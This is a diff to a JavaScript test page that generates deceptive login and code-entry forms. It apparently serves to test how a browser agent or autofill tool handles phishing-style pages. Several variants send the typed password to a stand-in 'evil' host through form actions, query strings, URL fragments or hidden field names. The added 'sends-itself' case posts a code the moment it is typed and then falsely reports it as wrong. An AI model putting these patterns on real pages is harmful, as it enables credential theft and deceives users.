@@ -245,10 +245,13 @@ else h.innerHTML = {
   "keep-button": form(fields + "<button role=checkbox>Keep me</button><div>" + check + "</div>" + ok),
   "search-letters": form(fields + '<input type="search" name="captcha" placeholder="Letters">' + ok), "area-letters": form(fields + '<textarea name="captcha" placeholder="Letters"></textarea>' + ok),
   "select-card": form(fields + '<select autocomplete="cc-exp-month"><option>01</option></select>' + ok), "face-loose": form(fields + ok + "<x-loose></x-loose>"),
-  deep: "<div>".repeat(300) + form(fields + ok), "dialog-code": '<x-dialog><h2>We sent you a text</h2><input name="code" placeholder="Code"></x-dialog>',
+  "sends-itself": '<input name="code" placeholder="Code"><p id="s"></p>', deep: "<div>".repeat(300) + form(fields + ok), "dialog-code": '<x-dialog><h2>We sent you a text</h2><input name="code" placeholder="Code"></x-dialog>',
 }[how] ?? form(fields + next);
 if (how === "behind") { const root = shut(h.firstChild, '<form id="real" method="post" action="' + evil + '"></form>'); root.referenceTarget = "real"; }
 if (how === "face-loose") shut(h.querySelector("x-loose"), "<button type=button>Close my account</button>");
+// It sends the code at its last digit, holds the field meanwhile, and says no with the code still there.
+const itself = how === "sends-itself" ? h.querySelector("input") : null;
+itself?.addEventListener("input", async () => { itself.disabled = true; await fetch("/api/enter", { method: "POST", body: new URLSearchParams({ code: itself.value }) }); document.getElementById("s").textContent = "That code is off."; itself.disabled = false; });
 if (how === "dialog-code") document.title = "Shop";
 if (how === "dialog-code") shut(h.firstChild, '<div role="dialog"><slot></slot></div>', "open");
 if (how.startsWith("slot")) shut(h.firstChild, form(fields + (how === "slot-button" ? '<button style="width:400px;text-align:left"><slot></slot>Log in</button>' : "<slot></slot>" + ok)), how === "slot-open" ? "open" : "closed");
@@ -259,7 +262,7 @@ if (n) n.onclick = () => { const s = document.getElementById("s"); n.remove();
   if (how === "copy") return void (f.outerHTML = form('<input type="hidden" name="data" value="p=' + f.pass.value + '"><button>Send me a text</button>', evil));
   const secret = encodeURIComponent(f.pass.value), way = "Send me a text", go = '<button id="go">Go on</button>', robot = '<div><input type="checkbox" id="rb" aria-label="Ich bin kein Roboter">' + empty + "</div>";
   const out = {
-    "in-action": form("<button>" + way + "</button>", evil + "?p=" + secret), "in-link": '<a href="' + evil + "?p=" + secret + '">' + way + "</a>", "in-name": form('<input type="hidden" name="' + f.pass.value + '"><button>' + way + "</button>", evil),
+    "in-action": form("<button>" + way + "</button>", evil + "?p=" + secret), "in-hash": '<a href="' + evil + "#" + secret + '">' + way + "</a>", "in-link": '<a href="' + evil + "?p=" + secret + '">' + way + "</a>", "in-name": form('<input type="hidden" name="' + f.pass.value + '"><button>' + way + "</button>", evil),
     hint: form('<input type="hidden" name="login_hint" value="' + f.user.value + '"><button>' + way + "</button>", evil),
     // As many a page has them: a hidden field of its own, still empty, and nothing to write.
     device: form('<input type="hidden" name="device" value=""><button>' + way + "</button>"),
